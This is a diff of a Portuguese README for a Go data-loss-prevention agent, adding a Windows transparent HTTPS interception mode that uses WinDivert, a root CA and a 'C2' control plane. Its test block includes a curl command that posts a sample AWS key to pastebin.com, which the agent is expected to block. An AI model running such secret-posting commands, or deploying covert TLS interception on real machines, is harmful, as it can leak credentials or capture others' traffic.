@@ -7,7 +7,7 @@
 [![Go Version](https://img.shields.io/badge/Go-1.25%2B-00ADD8?style=flat-square&logo=go)](https://go.dev/)
 [![CGO](https://img.shields.io/badge/CGO-0%20(Pure%20Go)-10B981?style=flat-square)](#instala%C3%A7%C3%A3o)
 [![Architecture](https://img.shields.io/badge/Architecture-DDD%20Modular-0EA5E9?style=flat-square)](#arquitetura-seguran%C3%A7a-e-contribui%C3%A7%C3%A3o)
-[![Status](https://img.shields.io/badge/Status-Fase%202%20Conclu%C3%ADda-22C55E?style=flat-square)](#o-que-%C3%A9-o-anjo)
+[![Status](https://img.shields.io/badge/Status-Fase%203%20Conclu%C3%ADda-22C55E?style=flat-square)](#o-que-%C3%A9-o-anjo)
 [![Tests](https://img.shields.io/badge/Tests-Race%20%2B%20E2E-6366F1?style=flat-square)](#port%C3%B5es-de-qualidade-e-fluxo-git)
 
 [O que é o Anjo?](#o-que-%C3%A9-o-anjo) •
@@ -21,7 +21,7 @@
 
 ---
 
-> **Status Atual**: **Fase 2 concluída** — Core DDD + Proxy HTTP/HTTPS MITM explícito (`127.0.0.1:8080`) + Plano de Controle `cmd/c2` (API REST `/api/v1/*`, PostgreSQL + cache *write-through* `ETag`/`304`, Bot Telegram SOC) + Fila offline *store-and-forward* em `bbolt` + Contratos JSON Schema versionados.
+> **Status Atual**: **Fase 3 concluída** — Core DDD + Proxy HTTP/HTTPS MITM explícito (`127.0.0.1:8080`) + Interceptação Transparente Windows via WinDivert (`--transparent`, portas `80`/`443` por SNI, prevenção de loop por PID e Fail-Open) + Plano de Controle `cmd/c2` (Docker/PostgreSQL + cache `ETag`/`304` + Bot Telegram) + Fila offline `bbolt`.
 
 ---
 
@@ -194,6 +194,34 @@ CGO_ENABLED=0 GOOS=windows GOARCH=amd64 go build -o bin/anjo-c2.exe ./cmd/c2
 | `--c2-token` | `env C2_AGENT_TOKEN` | Bearer token exclusivo do agente |
 | `--sync-interval` | `60s` | Intervalo de polling condicional (`If-None-Match` → `304`) |
 | `--max-pending-alerts` | `10000` | Teto de alertas retidos em disco se o C2 ficar offline |
+| `--transparent` | `false` | Ativa interceptação transparente portas `80`/`443` via WinDivert (Windows, requer Admin) |
+| `--transparent-http-listen` | `0.0.0.0:18080` | Listener transparente HTTP local (destino do DNAT da porta 80) |
+| `--transparent-https-listen` | `0.0.0.0:18443` | Listener transparente HTTPS/SNI local (destino do DNAT da porta 443) |
+
+### Modo Transparente no Windows (WinDivert — Fase 3)
+
+Sem configurar proxy no navegador ou no sistema operacional, o agente captura pacotes TCP de saída nas portas `80` e `443` usando `WinDivert.dll` (carregada dinamicamente via `NewLazyDLL`, zero CGO):
+
+- **Requisitos**: executar como **Administrador** com `WinDivert.dll` e `WinDivert64.sys` (WinDivert 2.2+) no mesmo diretório de `anjo-agent.exe` e a Root CA (`ca.crt`) instalada em `Cert:\LocalMachine\Root`.
+- **Prevenção de Loop por PID**: a camada `WINDIVERT_LAYER_FLOW` mapeia `(IP/porta local/remota) → PID` e ignora 100% do tráfego originado pelo `os.Getpid()` do próprio agente (conexões upstream, sync com C2 e Telegram).
+- **Garantia de Fail-Open**: em encerramento (`Ctrl+C`) ou queda abrupta (`Stop-Process -Name anjo-agent -Force`), o fechamento dos handles WinDivert restaura imediatamente (< 3s) a conectividade direta da estação.
+
+```powershell
+# PowerShell como Administrador (sem proxy configurado no Windows)
+.\anjo-agent.exe --transparent `
+  --state-db .\data\agent-state.db `
+  --policy .\policy.example.json `
+  --c2-url http://<IP-VM-UBUNTU>:9090 `
+  --c2-token "<C2_AGENT_TOKEN>" `
+  --ca-cert .\certs\ca.crt --ca-key .\certs\ca.key --gen-ca
+
+# Em outro terminal (sem -x proxy!): esperado HTTP/1.1 403 Forbidden
+curl.exe -i -X POST https://pastebin.com/api/api_post.php -d "secret=AKIAIOSFODNN7EXAMPLE"
+
+# Teste de Fail-Open abrupto: encerrar processo e validar retorno imediato da rede direta
+Stop-Process -Name anjo-agent -Force
+curl.exe -I https://example.com
+```
 
 ### Flags do Plano de Controle (`anjo-c2`)
 
